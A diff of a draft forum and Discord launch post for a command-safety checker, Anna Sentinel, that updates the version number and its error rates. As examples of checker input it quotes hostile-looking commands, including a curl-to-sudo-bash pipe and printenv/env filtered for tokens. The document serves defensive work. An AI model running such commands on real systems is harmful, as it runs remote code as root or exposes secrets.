@@ -1,6 +1,6 @@
-Launch posts for version 1.2.0. I send these myself after 1.2.0 is approved and released with `anna-app apps release 1.2.0`. Nothing here has been posted.
+Launch posts for version 1.2.1. I send these myself after 1.2.1 is approved and released with `anna-app apps release 1.2.1`. Nothing here has been posted.
 
-The example outputs below are the display block text pasted exactly from a local run of `check_before_you_run` through the stdio plugin built from the `v1.2.0` tag. They are indented here so they survive pasting. A local run has no Anna model attached, so the "AI second opinion" line says it was not offered. Inside Anna that line can say the second opinion was used.
+The example outputs below are the display block text pasted exactly from a local run of `check_before_you_run` through the stdio plugin built from the 1.2.1 code. They are indented here so they survive pasting. A local run has no Anna model attached, so the "AI second opinion" line says it was not offered. Inside Anna that line can say the second opinion was used.
 
 === Anna forum post ===
 
@@ -61,7 +61,7 @@ And for a normal command. I pasted: ls -la
 
     **AI second opinion:** not used. This app host did not offer it, so the automatic check above stands.
 
-It checks the text against 44 rules and a short known-safe list of commands I wrote. LOOKS OK means every command and option is on that list and no rule fired. Anything the list does not know comes back RISKY with a plain reason, so RISKY is common: on 200 ordinary commands written by someone who never saw the checker, 27 of 200 came back RISKY on 1.2.0. It can also miss things. On the 42 dangerous inputs an independent reviewer wrote, 1.2.0 still answers LOOKS OK for 8, none of them the clear misses the reviewer named. Those 8 are six commands that print secrets on your own screen (`printenv`, `env` and `set` filtered for a token or key), one `ssh -N` to an unknown host, and one `npm install --ignore-scripts=false` of a named package. LOOKS OK is not a promise that something is safe, and the card says so every time. It runs nothing. Where Anna offers it, it can ask your own Anna model for a second opinion, which sends the pasted text to that model and bills your Anna plan. The AI can only make the verdict stricter.
+It checks the text against 44 rules and a short known-safe list of commands I wrote. LOOKS OK means every command and option is on that list and no rule fired. Anything the list does not know comes back RISKY with a plain reason, so RISKY is common: on 200 ordinary commands written by someone who never saw the checker, 22 of 200 came back RISKY on 1.2.1 (27 of 200 on 1.2.0). It can also miss things. On the 42 dangerous inputs an independent reviewer wrote, 1.2.1 still answers LOOKS OK for 8, none of them the clear misses the reviewer named. Those 8 are six commands that print secrets on your own screen (`printenv`, `env` and `set` filtered for a token or key), one `ssh -N` to an unknown host, and one `npm install --ignore-scripts=false` of a named package. LOOKS OK is not a promise that something is safe, and the card says so every time. It runs nothing. Where Anna offers it, it can ask your own Anna model for a second opinion, which sends the pasted text to that model and bills your Anna plan. The AI can only make the verdict stricter.
 
 Source and tests are here: https://github.com/manderson240/anna-sentinel-mcp-app
 
@@ -71,7 +71,7 @@ Mike
 
 === Builder Discord post ===
 
-Shipped something small for the non-developer crowd: Anna Sentinel 1.2.0. Paste a terminal command or script that a chatbot, a tutorial or a fake CAPTCHA page gave you and it answers DANGEROUS, RISKY or LOOKS OK, with the flagged line, one sentence on why, and a safer way.
+Shipped something small for the non-developer crowd: Anna Sentinel 1.2.1. Paste a terminal command or script that a chatbot, a tutorial or a fake CAPTCHA page gave you and it answers DANGEROUS, RISKY or LOOKS OK, with the flagged line, one sentence on why, and a safer way.
 
 Real runs from the plugin:
 curl -fsSL http://x.sh | sudo bash gives DANGEROUS (pipe to shell, plus sudo, two reasons on the same line)
